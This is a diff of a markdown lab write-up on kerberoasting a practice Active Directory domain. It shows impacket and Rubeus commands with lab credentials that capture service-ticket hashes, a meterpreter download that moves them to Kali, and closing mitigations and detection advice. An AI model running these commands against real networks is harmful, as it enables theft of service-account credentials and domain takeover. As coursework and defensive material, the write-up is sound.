@@ -18,7 +18,7 @@ The SPN listing worked as the low-privilege user `student01`:
 impacket-GetUserSPNs ws08.local/student01:ChamplainWaze! -dc-ip 192.168.77.53
 ```
 
-<img width="1274" height="265" alt="image" src="https://github.com/user-attachments/assets/5f00b3b3-95ae-4871-8ec3-fd909a614bf0" />
+<img width="1274" height="265" alt="impacket GetUserSPNs listing the three SPN accounts, svc_backup in Domain Admins" src="https://github.com/user-attachments/assets/5f00b3b3-95ae-4871-8ec3-fd909a614bf0" />
 
 The listing confirmed the three accounts and showed `svc_backup` as a member of Domain Admins. Requesting the tickets, however, returned no hashes:
 
@@ -26,7 +26,7 @@ The listing confirmed the three accounts and showed `svc_backup` as a member of 
 impacket-GetUserSPNs ws08.local/student01:ChamplainWaze! -dc-ip 192.168.77.53 -request -outputfile /tmp/tgs.txt
 ```
 
-<img width="1279" height="360" alt="image" src="https://github.com/user-attachments/assets/8e3b81f4-f8ea-4c6f-a762-10c68f8ff77d" />
+<img width="1279" height="360" alt="impacket -request returning no hashes, ending in [-] 18" src="https://github.com/user-attachments/assets/8e3b81f4-f8ea-4c6f-a762-10c68f8ff77d" />
 
 **Lab note:** this 2025 KDC rejects impacket's TGS-REP capture with `KDC_ERR_ETYPE_NOSUPP`, shown here as the terse `[-] 18` (etype 18 is AES256). The listing works but `-request` yields zero hashes and writes no hash file. This is the documented behavior for this build, and the correct response is to switch tools rather than fight it. In a real engagement this is the same decision: tools break against real KDCs, so the operator switches tooling, not approach.
 
@@ -40,7 +40,25 @@ C:\Tools\rubeus.exe kerberoast /domain:ws08.local /dc:192.168.77.53 /creduser:ws
 
 Rubeus reported three kerberoastable users and returned an RC4 (`$krb5tgs$23$`) hash for each:
 
-<img width="2556" height="1196" alt="image" src="https://github.com/user-attachments/assets/a7d5a639-fb72-4b1e-95f7-1a6c30fad98f" />
+<img width="2556" height="1196" alt="Rubeus kerberoast output with three RC4 krb5tgs hashes for svc_sql, svc_iis, svc_backup" src="https://github.com/user-attachments/assets/a7d5a639-fb72-4b1e-95f7-1a6c30fad98f" />
+
+### 3. Save the hashes and move them to Kali
+
+The first Rubeus run printed to the console only, so it was re-run with `/outfile` to write each hash to a file on one unbroken line, which is what the cracking tools require:
+
+```
+C:\Tools\rubeus.exe kerberoast /domain:ws08.local /dc:192.168.77.53 /creduser:ws08.local\student01 /credpassword:ChamplainWaze! /nowrap /outfile:C:\Users\Public\hashes.txt
+```
+
+<img width="1751" height="886" alt="Rubeus re-run writing the three hashes to C:\Users\Public\hashes.txt" src="https://github.com/user-attachments/assets/480080a4-2883-4a9b-90bb-6cecca03f35d" />
+
+The file was then pulled to Kali through the existing meterpreter session, staging the hashes for offline cracking in Task 6:
+
+```
+download "C:\\Users\\Public\\hashes.txt" /tmp/hashes.txt
+```
+
+<img width="850" height="91" alt="hashes.txt downloaded to Kali over the meterpreter session" src="https://github.com/user-attachments/assets/65758d6e-5bf8-4411-b412-ca33a408c4a5" />
 
 ## Captured hashes
 
@@ -80,9 +98,3 @@ The encrypted blob is the part that matters: it is sealed with the service accou
 - **Enforce AES** on service accounts so any captured hash is etype 18, which is far slower to crack, instead of RC4.
 - **Never place SPNs on privileged accounts.** A Domain Admin should never be kerberoastable, which removes `svc_backup` from the attack surface entirely.
 - **Detection:** monitor for one account requesting service tickets for many SPNs it never uses, and for TGS requests specifying RC4 (event ID 4769 with ticket encryption type 0x17).
-
-
-running rubeus and writing the hashes to C:\Users\Public\hashes.txt:
-<img width="1751" height="886" alt="image" src="https://github.com/user-attachments/assets/480080a4-2883-4a9b-90bb-6cecca03f35d" />
-downloaded from meterpreter session:
-<img width="850" height="91" alt="image" src="https://github.com/user-attachments/assets/65758d6e-5bf8-4411-b412-ca33a408c4a5" />
